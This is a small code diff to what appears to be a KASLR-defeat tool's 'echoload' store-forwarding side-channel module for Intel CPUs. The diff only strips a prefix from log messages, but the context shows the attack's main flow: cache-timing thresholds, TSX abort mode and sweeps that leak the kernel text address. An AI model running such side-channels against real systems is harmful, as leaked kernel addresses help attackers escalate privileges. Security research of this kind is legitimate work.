@@ -262,7 +262,7 @@ int main(void) {
 
   kasld_info("trying the echoload store-forwarding side-channel ...");
   if (!is_intel_cpu()) {
-    kasld_err("echoload: not an Intel CPU; attack not applicable");
+    kasld_err("not an Intel CPU; attack not applicable");
     return kasld_disp_absent("not an Intel CPU");
   }
 
@@ -279,13 +279,12 @@ int main(void) {
 #if ECHOLOAD_USE_TSX
   use_tsx = has_rtm();
   if (use_tsx)
-    kasld_info("echoload: using TSX abort mode");
+    kasld_info("using TSX abort mode");
   else
-    kasld_info("echoload: TSX not available, falling back to %s mode",
-               fallback_mode);
+    kasld_info("TSX not available, falling back to %s mode", fallback_mode);
 #else
   use_tsx = 0;
-  kasld_info("echoload: using %s mode", fallback_mode);
+  kasld_info("using %s mode", fallback_mode);
 #endif
 
   if (!use_tsx) {
@@ -295,8 +294,7 @@ int main(void) {
   memset(probe, 1, sizeof(probe));
 
   cache_miss_threshold = detect_flush_reload_threshold();
-  kasld_info("echoload: cache miss threshold: %zu cycles",
-             cache_miss_threshold);
+  kasld_info("cache miss threshold: %zu cycles", cache_miss_threshold);
 
   /* Pin to a single core to reduce noise */
   pin_cpu_current();
@@ -304,7 +302,7 @@ int main(void) {
   unsigned long addr = echoload_sweep(use_tsx);
 
   if (!addr) {
-    kasld_err("echoload: no kernel mapping detected "
+    kasld_err("no kernel mapping detected "
               "(CPU may not be vulnerable)");
     return kasld_disp_inconclusive(
         "no kernel mapping (CPU may not be vulnerable)");
@@ -314,7 +312,7 @@ int main(void) {
    * match. If any sweep disagrees, the result is rejected entirely. */
   for (int v = 0; v < ECHOLOAD_VERIFY; v++) {
     if (addr != echoload_sweep(use_tsx)) {
-      kasld_err("echoload: inconsistent results. Aborting ...");
+      kasld_err("inconsistent results. Aborting ...");
       return kasld_disp_inconclusive(
           "inconsistent results (noise); a quieter run may resolve");
     }
@@ -341,7 +339,7 @@ int main(void) {
     break;
   }
 
-  kasld_found("echoload: %s = 0x%016lx", symbol ? symbol : "kernel text", addr);
+  kasld_found("%s = 0x%016lx", symbol ? symbol : "kernel text", addr);
   kasld_result_sample(KASLD_TYPE_VIRT, REGION_KERNEL_TEXT, addr, symbol,
                       CONF_TIMING);
 
